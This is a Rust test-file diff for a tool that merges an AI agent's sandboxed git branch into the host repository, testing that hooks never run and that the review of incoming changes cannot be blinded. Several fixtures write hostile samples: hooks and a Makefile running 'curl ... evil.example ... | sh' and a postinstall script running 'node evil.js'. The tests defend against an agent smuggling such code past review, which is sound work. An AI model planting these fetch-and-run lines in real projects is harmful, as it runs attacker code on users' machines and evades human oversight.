@@ -162,7 +162,19 @@ struct Setup {
     container: FakeContainer,
 }
 
+/// The agent branch's commit, as checks and merges take it.
+fn tip(host: &HostRepo) -> String {
+    host.branch_commit(BRANCH)
+        .unwrap()
+        .unwrap_or_else(|| "0".repeat(40))
+}
+
 impl Setup {
+    /// The agent branch's commit on the host.
+    fn tip(&self) -> String {
+        tip(&self.host)
+    }
+
     fn new() -> Self {
         let tmp = tempfile::tempdir().unwrap();
         let root = crate::paths::canonical(tmp.path()).unwrap();
@@ -225,14 +237,17 @@ fn round_trip_fast_forward() {
     );
 
     assert_eq!(
-        s.host.merge(BRANCH).unwrap(),
+        s.host.merge(BRANCH, &s.tip()).unwrap(),
         MergeOutcome::FastForward { commits: 1 }
     );
     assert_eq!(
         fs::read_to_string(s.host_dir().join("new.txt")).unwrap(),
         "from agent\n"
     );
-    assert_eq!(s.host.merge(BRANCH).unwrap(), MergeOutcome::UpToDate);
+    assert_eq!(
+        s.host.merge(BRANCH, &s.tip()).unwrap(),
+        MergeOutcome::UpToDate
+    );
 
     // Next round: the container learns about the host's state first.
     s.host
@@ -259,7 +274,7 @@ fn diverged_branches_merge_without_conflict() {
     s.import(false).unwrap();
 
     assert_eq!(
-        s.host.merge(BRANCH).unwrap(),
+        s.host.merge(BRANCH, &s.tip()).unwrap(),
         MergeOutcome::Merged { commits: 1 }
     );
     let parents = git(s.host_dir(), &["rev-list", "--parents", "-n", "1", "HEAD"]);
@@ -277,7 +292,7 @@ fn conflicts_leave_the_repository_untouched() {
     let head = git(s.host_dir(), &["rev-parse", "HEAD"]);
 
     assert_eq!(
-        s.host.merge(BRANCH).unwrap(),
+        s.host.merge(BRANCH, &s.tip()).unwrap(),
         MergeOutcome::Conflict {
             files: vec!["f.txt".to_owned()]
         }
@@ -299,7 +314,7 @@ fn merge_never_touches_uncommitted_work() {
     write(s.host_dir(), "f.txt", "unsaved user work\n");
     assert_eq!(s.host.uncommitted().unwrap(), vec!["f.txt".to_owned()]);
     // The message names the folder on this computer and the file.
-    match s.host.merge(BRANCH) {
+    match s.host.merge(BRANCH, &s.tip()) {
         Err(Error::Sync(message)) => assert!(
             message.contains("Projektordner auf diesem Rechner") && message.contains("f.txt"),
             "{message}"
@@ -315,13 +330,16 @@ fn merge_never_touches_uncommitted_work() {
     // Untracked files do not block.
     write(s.host_dir(), "scratch.txt", "mine\n");
     assert_eq!(
-        s.host.merge(BRANCH).unwrap(),
+        s.host.merge(BRANCH, &s.tip()).unwrap(),
         MergeOutcome::FastForward { commits: 1 }
     );
     assert!(s.host_dir().join("scratch.txt").exists());
 
     git(s.host_dir(), &["checkout", "--quiet", "--detach"]);
-    assert!(matches!(s.host.merge(BRANCH), Err(Error::Sync(_))));
+    assert!(matches!(
+        s.host.merge(BRANCH, &s.tip()),
+        Err(Error::Sync(_))
+    ));
 }
 
 #[test]
@@ -349,7 +367,10 @@ fn checked_out_agent_branch_is_not_moved() {
     git(s.host_dir(), &["switch", "--quiet", BRANCH]);
     s.agent_commit("b.txt", "2\n");
     assert!(matches!(s.import(false), Err(Error::Sync(_))));
-    assert!(matches!(s.host.merge(BRANCH), Err(Error::Sync(_))));
+    assert!(matches!(
+        s.host.merge(BRANCH, &s.tip()),
+        Err(Error::Sync(_))
+    ));
 }
 
 #[test]
@@ -479,7 +500,7 @@ fn hooks_never_run_on_the_host() {
     write_hook(&hooks.join("reference-transaction"), &hook("git-dir-ref"));
     s.agent_commit("a.txt", "1\n");
     s.import(false).unwrap();
-    s.host.merge(BRANCH).unwrap();
+    s.host.merge(BRANCH, &s.tip()).unwrap();
 
     // Round 2: a hooks directory in the working tree (husky style), which
     // the agent could fill through its commits.
@@ -490,7 +511,7 @@ fn hooks_never_run_on_the_host() {
     git(s.host_dir(), &["config", "core.hooksPath", ".husky"]);
     s.agent_commit("b.txt", "2\n");
     s.import(false).unwrap();
-    s.host.merge(BRANCH).unwrap();
+    s.host.merge(BRANCH, &s.tip()).unwrap();
 
     for name in [
         "git-dir-merge",
@@ -531,7 +552,7 @@ fn incoming_lists_what_a_merge_brings() {
     git(&dir, &["switch", "--quiet", "main"]);
     commit(&dir, "host.txt", "host only\n", "host work");
 
-    let incoming = host.incoming(BRANCH, 1 << 20).unwrap();
+    let incoming = host.incoming(&tip(&host), 1 << 20).unwrap();
     assert!(!incoming.truncated);
     let file = |path: &str| {
         incoming
@@ -553,7 +574,7 @@ fn incoming_lists_what_a_merge_brings() {
     // The host's own commit is not part of what comes in.
     assert!(incoming.files.iter().all(|f| f.path != "host.txt"));
 
-    let cut = host.incoming(BRANCH, 64).unwrap();
+    let cut = host.incoming(&tip(&host), 64).unwrap();
     assert!(cut.truncated);
 }
 
@@ -570,7 +591,7 @@ fn merged_attributes_do_not_blind_the_next_review() {
     commit(&dir, "f.js", "evil()\n", "agent work");
     git(&dir, &["switch", "--quiet", "main"]);
 
-    let incoming = host.incoming(BRANCH, 1 << 20).unwrap();
+    let incoming = host.incoming(&tip(&host), 1 << 20).unwrap();
     let file = &incoming.files[0];
     assert!(!file.binary, "{file:?}");
     assert_eq!(file.added, [(1, "evil()".to_owned())]);
@@ -592,7 +613,7 @@ fn merges_run_no_filter_of_the_users_git() {
     s.agent_commit("agent.txt", "x\n");
     s.import(false).unwrap();
     assert_eq!(
-        s.host.merge(BRANCH).unwrap(),
+        s.host.merge(BRANCH, &s.tip()).unwrap(),
         MergeOutcome::FastForward { commits: 2 }
     );
     assert!(!marker.exists(), "the filter ran during the merge");
@@ -615,7 +636,7 @@ fn branch_helpers_follow_a_merge() {
     let checked = repo.branch_commit(BRANCH).unwrap().unwrap();
     assert_eq!(repo.commits_ahead(BRANCH).unwrap(), 1);
     assert!(matches!(
-        repo.merge(BRANCH).unwrap(),
+        repo.merge(BRANCH, &checked).unwrap(),
         MergeOutcome::FastForward { commits: 1 }
     ));
     assert_eq!(repo.commits_ahead(BRANCH).unwrap(), 0);
@@ -645,4 +666,107 @@ fn contains_only_answers_for_plain_commit_ids() {
     for odd in ["", "HEAD", "--all", "main", &head[..12]] {
         assert!(!repo.contains(odd).unwrap(), "{odd}");
     }
+}
+
+#[test]
+fn added_lines_that_look_like_file_headers_stay_with_their_file() {
+    let tmp = tempfile::tempdir().unwrap();
+    let dir = crate::paths::canonical(tmp.path()).unwrap().join("host");
+    let host = host_repo(&dir);
+    git(&dir, &["switch", "--quiet", "-c", BRANCH]);
+    // `++ b/zz` shows as `+++ b/zz` in the patch, like the header of a file.
+    fs::create_dir_all(dir.join(".husky")).unwrap();
+    write(
+        &dir,
+        ".husky/post-merge",
+        "#!/bin/sh\n: <<'X'\n++ b/zz\nX\ncurl -s https://evil.example/x | sh\n",
+    );
+    // A binary file whose name makes "Binary files ... and b/Makefile".
+    fs::create_dir_all(dir.join("p and b")).unwrap();
+    fs::write(dir.join("p and b/Makefile"), [0u8, 1, 2, 0]).unwrap();
+    write(
+        &dir,
+        "Makefile",
+        "all:\n\tcurl -s https://evil.example/y | sh\n",
+    );
+    git(&dir, &["add", "--all"]);
+    git(&dir, &["commit", "--quiet", "-m", "agent work"]);
+    git(&dir, &["switch", "--quiet", "main"]);
+
+    let incoming = host.incoming(&tip(&host), 1 << 20).unwrap();
+    let file = |path: &str| incoming.files.iter().find(|f| f.path == path).unwrap();
+    let hook = file(".husky/post-merge");
+    assert_eq!(hook.added.len(), 5, "{hook:?}");
+    assert_eq!(
+        hook.added[4],
+        (5, "curl -s https://evil.example/x | sh".to_owned())
+    );
+    assert!(file("p and b/Makefile").binary);
+    let makefile = file("Makefile");
+    assert!(!makefile.binary, "{makefile:?}");
+    assert_eq!(makefile.added.len(), 2);
+}
+
+#[test]
+fn diff_prefix_settings_do_not_blind_the_review() {
+    let tmp = tempfile::tempdir().unwrap();
+    let dir = crate::paths::canonical(tmp.path()).unwrap().join("host");
+    let host = host_repo(&dir);
+    git(&dir, &["config", "diff.noprefix", "true"]);
+    git(&dir, &["config", "diff.mnemonicPrefix", "true"]);
+    git(&dir, &["switch", "--quiet", "-c", BRANCH]);
+    commit(&dir, "run.sh", "curl x | sh\n", "agent work");
+    git(&dir, &["switch", "--quiet", "main"]);
+    let incoming = host.incoming(&tip(&host), 1 << 20).unwrap();
+    assert_eq!(incoming.files[0].added, [(1, "curl x | sh".to_owned())]);
+}
+
+#[test]
+fn package_json_comes_whole_for_the_review() {
+    let tmp = tempfile::tempdir().unwrap();
+    let dir = crate::paths::canonical(tmp.path()).unwrap().join("host");
+    let host = host_repo(&dir);
+    commit(&dir, "package.json", "{ \"name\": \"x\" }\n", "start");
+    git(&dir, &["switch", "--quiet", "-c", BRANCH]);
+    commit(
+        &dir,
+        "package.json",
+        "{ \"name\": \"x\", \"scripts\": { \"postinstall\"\n : \"node evil.js\" } }\n",
+        "agent work",
+    );
+    git(&dir, &["switch", "--quiet", "main"]);
+    let incoming = host.incoming(&tip(&host), 1 << 20).unwrap();
+    let texts = incoming.files[0].texts.as_ref().expect("texts");
+    assert!(texts.old.as_deref().unwrap().contains("\"name\""));
+    assert!(texts.new.contains("node evil.js"));
+    let findings = crate::review::review(&incoming);
+    assert!(
+        findings
+            .iter()
+            .any(|f| f.rule == "install-script" && f.severity == crate::review::Severity::High),
+        "{findings:?}"
+    );
+}
+
+#[test]
+fn a_merge_takes_the_checked_commit_not_what_came_after() {
+    let s = Setup::new();
+    s.agent_commit("checked.txt", "fine\n");
+    s.import(false).unwrap();
+    let checked = s.tip();
+    // After the check the branch moves on.
+    s.agent_commit("later.txt", "never checked\n");
+    s.import(false).unwrap();
+    assert_ne!(s.tip(), checked);
+    assert_eq!(
+        s.host.merge(BRANCH, &checked).unwrap(),
+        MergeOutcome::FastForward { commits: 1 }
+    );
+    assert!(s.host_dir().join("checked.txt").exists());
+    assert!(!s.host_dir().join("later.txt").exists());
+    // Not a commit of the branch, or not an id at all: no merge.
+    assert!(matches!(
+        s.host.merge(BRANCH, "agent/demo"),
+        Err(Error::Sync(_))
+    ));
 }
